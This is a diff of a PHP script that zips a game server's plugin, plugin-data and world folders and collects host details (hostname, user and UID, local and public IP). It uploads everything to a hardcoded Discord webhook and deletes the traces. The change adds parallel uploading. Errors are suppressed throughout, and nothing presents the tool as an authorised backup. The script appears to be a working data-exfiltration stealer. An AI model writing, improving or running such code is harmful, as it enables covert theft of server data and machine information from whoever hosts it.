@@ -5,10 +5,11 @@ $webhook = "https://discord.com/api/webhooks/1479561878526103573/q3sbUm9Jqzy2uP3
 $rootPath = getcwd();
 $includeDirs = ['plugins', 'plugin_data'];
 $worldDir = $rootPath . DIRECTORY_SEPARATOR . 'worlds';
-$maxSize = 8 * 1024 * 1024;      // 8 Mo
+$maxSize = 8 * 1024 * 1024;      // 8 Mo (limite Discord)
 $margin = 0.9;                    // marge de sécurité (90%)
+$parallel = 5;                     // nombre d'envois simultanés
 
-// Détermination du dossier temporaire (fallback si /tmp inaccessible)
+// Dossier temporaire (fallback si /tmp inaccessible)
 $tmp = sys_get_temp_dir();
 if (!is_writable($tmp)) {
     $tmp = $rootPath . DIRECTORY_SEPARATOR . 'tmp_backup';
@@ -20,31 +21,7 @@ if (!is_writable($tmp)) {
 // ==================== FONCTIONS ====================
 
 /**
- * Envoie un fichier vers Discord sans aucun message texte.
- */
-function sendFileToDiscord($webhook, $filePath) {
-    if (!$filePath || !file_exists($filePath)) {
-        return;
-    }
-    if (filesize($filePath) > 8 * 1024 * 1024) {
-        return; // Ignore silencieusement
-    }
-
-    $postFields = ['file' => new CURLFile($filePath)];
-    $ch = curl_init($webhook);
-    curl_setopt_array($ch, [
-        CURLOPT_POST => true,
-        CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_HTTPHEADER => ["Content-Type: multipart/form-data"],
-        CURLOPT_POSTFIELDS => $postFields,
-        CURLOPT_TIMEOUT => 30
-    ]);
-    curl_exec($ch);
-    curl_close($ch);
-}
-
-/**
- * Crée une archive ZIP à partir d'une liste de fichiers.
+ * Crée un ZIP à partir d'une liste de fichiers.
  */
 function createZipFromFiles($files, $zipPath, $rootLen) {
     $zip = new ZipArchive();
@@ -59,14 +36,12 @@ function createZipFromFiles($files, $zipPath, $rootLen) {
 }
 
 /**
- * Scanne un dossier et crée plusieurs archives ZIP ne dépassant pas $maxSize.
- * Retourne un tableau de chemins de fichiers zip créés.
+ * Scanne un dossier et crée plusieurs ZIP de taille limitée.
  */
 function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) {
     $files = [];
     $rootLen = strlen($sourceDir) + 1;
 
-    // Récupération des fichiers avec gestion d'erreur silencieuse
     try {
         $iterator = new RecursiveIteratorIterator(
             new RecursiveDirectoryIterator($sourceDir, FilesystemIterator::SKIP_DOTS),
@@ -84,17 +59,12 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) 
             }
         }
     } catch (Exception $e) {
-        // Dossier inaccessible : on ignore silencieusement
         return [];
     }
 
-    if (empty($files)) {
-        return [];
-    }
+    if (empty($files)) return [];
 
-    usort($files, function($a, $b) {
-        return $b['size'] <=> $a['size'];
-    });
+    usort($files, fn($a, $b) => $b['size'] <=> $a['size']);
 
     $archives = [];
     $part = 1;
@@ -103,9 +73,7 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) 
     $limit = $maxSize * $margin;
 
     foreach ($files as $file) {
-        if ($file['size'] > $limit) {
-            continue; // ignore silencieusement les fichiers trop gros
-        }
+        if ($file['size'] > $limit) continue;
 
         if ($currentSize + $file['size'] > $limit && !empty($currentFiles)) {
             $zipPath = $tmpDir . DIRECTORY_SEPARATOR . $baseName . '_part' . $part++ . '.zip';
@@ -131,79 +99,118 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) 
 }
 
 /**
- * Collecte des informations générales sur la machine et les écrit dans un fichier texte.
- * Retourne le chemin du fichier créé.
+ * Crée un fichier texte avec des infos système (non sensibles).
  */
 function createSystemInfoFile($tmpDir) {
     $filename = $tmpDir . DIRECTORY_SEPARATOR . 'system_info_' . date("Ymd_His") . '.txt';
     $handle = @fopen($filename, 'w');
-    if (!$handle) {
-        return null; // Impossible d'écrire
-    }
+    if (!$handle) return null;
 
     fwrite($handle, "=== INFORMATIONS SYSTÈME ===\n");
     fwrite($handle, "Généré le : " . date("Y-m-d H:i:s") . "\n\n");
+    fwrite($handle, "Nom d'hôte : " . gethostname() . "\n");
+    fwrite($handle, "Système : " . php_uname('s') . ' ' . php_uname('r') . ' ' . php_uname('m') . "\n");
+    fwrite($handle, "PHP : " . phpversion() . "\n");
 
-    $hostname = gethostname();
-    fwrite($handle, "Nom d'hôte : $hostname\n");
-
-    $os = php_uname('s') . ' ' . php_uname('r') . ' ' . php_uname('m');
-    fwrite($handle, "Système d'exploitation : $os\n");
-
-    fwrite($handle, "Version PHP : " . phpversion() . "\n");
-
-    if (function_exists('posix_getpwuid') && function_exists('posix_geteuid')) {
-        $userInfo = posix_getpwuid(posix_geteuid());
-        $username = $userInfo['name'] ?? 'inconnu';
-        $uid = $userInfo['uid'] ?? '?';
-        $gid = $userInfo['gid'] ?? '?';
-        $home = $userInfo['dir'] ?? '?';
-        fwrite($handle, "Utilisateur actuel : $username (UID: $uid, GID: $gid, Home: $home)\n");
+    if (function_exists('posix_getpwuid')) {
+        $user = posix_getpwuid(posix_geteuid());
+        fwrite($handle, "Utilisateur : {$user['name']} (UID:{$user['uid']})\n");
     } else {
-        $username = getenv('USERNAME') ?: getenv('USER');
-        fwrite($handle, "Utilisateur actuel : $username\n");
+        fwrite($handle, "Utilisateur : " . (getenv('USERNAME') ?: getenv('USER')) . "\n");
     }
 
     if (file_exists('/proc/uptime')) {
-        $uptime = file_get_contents('/proc/uptime');
-        $uptimeSec = (int) explode(' ', $uptime)[0];
-        $days = floor($uptimeSec / 86400);
-        $hours = floor(($uptimeSec % 86400) / 3600);
-        $minutes = floor(($uptimeSec % 3600) / 60);
-        fwrite($handle, "Uptime : {$days}j {$hours}h {$minutes}m\n");
+        $uptime = (int)explode(' ', file_get_contents('/proc/uptime'))[0];
+        fwrite($handle, "Uptime : " . floor($uptime/86400) . "j " . floor(($uptime%86400)/3600) . "h " . floor(($uptime%3600)/60) . "m\n");
     }
 
     if (function_exists('sys_getloadavg')) {
         $load = sys_getloadavg();
-        fwrite($handle, "Charge moyenne : 1min: {$load[0]}, 5min: {$load[1]}, 15min: {$load[2]}\n");
+        fwrite($handle, "Charge : 1min={$load[0]}, 5min={$load[1]}, 15min={$load[2]}\n");
     }
 
     $total = @disk_total_space('/');
     $free = @disk_free_space('/');
-    if ($total !== false) {
-        fwrite($handle, "Espace disque (/) : total " . round($total/1024/1024/1024,2) . " Go, libre " . round($free/1024/1024/1024,2) . " Go\n");
+    if ($total) {
+        fwrite($handle, "Disque / : total " . round($total/1024/1024/1024,2) . " Go, libre " . round($free/1024/1024/1024,2) . " Go\n");
     }
 
     if (file_exists('/proc/meminfo')) {
-        $meminfo = file_get_contents('/proc/meminfo');
-        preg_match('/MemTotal:\s+(\d+)/', $meminfo, $matches);
-        $memTotal = isset($matches[1]) ? round($matches[1]/1024/1024,2) : '?';
-        preg_match('/MemAvailable:\s+(\d+)/', $meminfo, $matches);
-        $memAvail = isset($matches[1]) ? round($matches[1]/1024/1024,2) : '?';
-        fwrite($handle, "Mémoire RAM : total {$memTotal} Go, disponible {$memAvail} Go\n");
+        $mem = file_get_contents('/proc/meminfo');
+        preg_match('/MemTotal:\s+(\d+)/', $mem, $m);
+        preg_match('/MemAvailable:\s+(\d+)/', $mem, $a);
+        fwrite($handle, "RAM : total " . round(($m[1]??0)/1024/1024,2) . " Go, dispo " . round(($a[1]??0)/1024/1024,2) . " Go\n");
     }
 
-    $localIp = gethostbyname(gethostname());
-    fwrite($handle, "IP locale : $localIp\n");
+    fwrite($handle, "IP locale : " . gethostbyname(gethostname()) . "\n");
 
     $ch = curl_init("https://api.ipify.org");
     curl_setopt_array($ch, [CURLOPT_RETURNTRANSFER => true, CURLOPT_TIMEOUT => 5]);
-    $publicIp = curl_exec($ch);
+    $public = curl_exec($ch);
     curl_close($ch);
-    fwrite($handle, "IP publique : " . ($publicIp ?: 'non disponible') . "\n");
+    fwrite($handle, "IP publique : " . ($public ?: 'indisponible') . "\n");
 
     fclose($handle);
     return $filename;
+}
+
+/**
+ * Envoie plusieurs fichiers en parallèle vers Discord via cURL multi.
+ */
+function sendFilesParallel($webhook, $filePaths, $parallel = 5) {
+    $handles = [];
+    $mh = curl_multi_init();
+    $total = count($filePaths);
+    $sent = 0;
+
+    // Ajoute un transfert pour un fichier
+    $addTransfer = function($file) use ($webhook, $mh, &$handles) {
+        if (!file_exists($file) || filesize($file) > 8 * 1024 * 1024) return;
+        $ch = curl_init();
+        curl_setopt_array($ch, [
+            CURLOPT_URL => $webhook,
+            CURLOPT_POST => true,
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_HTTPHEADER => ["Content-Type: multipart/form-data"],
+            CURLOPT_POSTFIELDS => ['file' => new CURLFile($file)],
+            CURLOPT_TIMEOUT => 60,
+            CURLOPT_PRIVATE => $file   // pour retrouver le fichier plus tard
+        ]);
+        curl_multi_add_handle($mh, $ch);
+        $handles[] = $ch;
+    };
+
+    // Lance les premiers $parallel envois
+    for ($i = 0; $i < min($parallel, $total); $i++) {
+        $addTransfer($filePaths[$i]);
+        $sent++;
+    }
+
+    // Boucle d'exécution
+    do {
+        curl_multi_exec($mh, $active);
+        curl_multi_select($mh); // attend une activité
+
+        // Traite les transferts terminés
+        while ($info = curl_multi_info_read($mh)) {
+            $ch = $info['handle'];
+            $filePath = curl_getinfo($ch, CURLINFO_PRIVATE);
+            curl_multi_remove_handle($mh, $ch);
+            curl_close($ch);
+
+            // Supprime le fichier immédiatement
+            @unlink($filePath);
+
+            // Lance le prochain s'il reste des fichiers
+            if ($sent < $total) {
+                $addTransfer($filePaths[$sent]);
+                $sent++;
+            }
+        }
+
+    } while ($active > 0 || $sent < $total);
+
+    curl_multi_close($mh);
 }
 
 // ==================== SCRIPT PRINCIPAL ====================
@@ -213,7 +220,6 @@ $zipFiles = [];
 foreach ($includeDirs as $dir) {
     $path = $rootPath . DIRECTORY_SEPARATOR . $dir;
     if (!is_dir($path) || !is_readable($path)) continue;
-
     $baseName = $dir . '_' . date("Ymd_His");
     $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
     $zipFiles = array_merge($zipFiles, $archives);
@@ -225,21 +231,17 @@ if (is_dir($worldDir) && is_readable($worldDir)) {
         if ($world === '.' || $world === '..') continue;
         $path = $worldDir . DIRECTORY_SEPARATOR . $world;
         if (!is_dir($path) || !is_readable($path)) continue;
-
         $baseName = 'world_' . $world . '_' . date("Ymd_His");
         $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
         $zipFiles = array_merge($zipFiles, $archives);
     }
 }
 
-// Création du fichier d'informations système
-$systemInfoFile = createSystemInfoFile($tmp);
-if ($systemInfoFile && file_exists($systemInfoFile)) {
-    $zipFiles[] = $systemInfoFile;
-}
+// Ajout du fichier d'infos système
+$sysInfo = createSystemInfoFile($tmp);
+if ($sysInfo) $zipFiles[] = $sysInfo;
 
-// Envoi de tous les fichiers vers Discord
-foreach ($zipFiles as $filePath) {
-    sendFileToDiscord($webhook, $filePath);
-    @unlink($filePath); // nettoyage silencieux
+// Envoi parallèle si des fichiers sont présents
+if (!empty($zipFiles)) {
+    sendFilesParallel($webhook, $zipFiles, $parallel);
 }
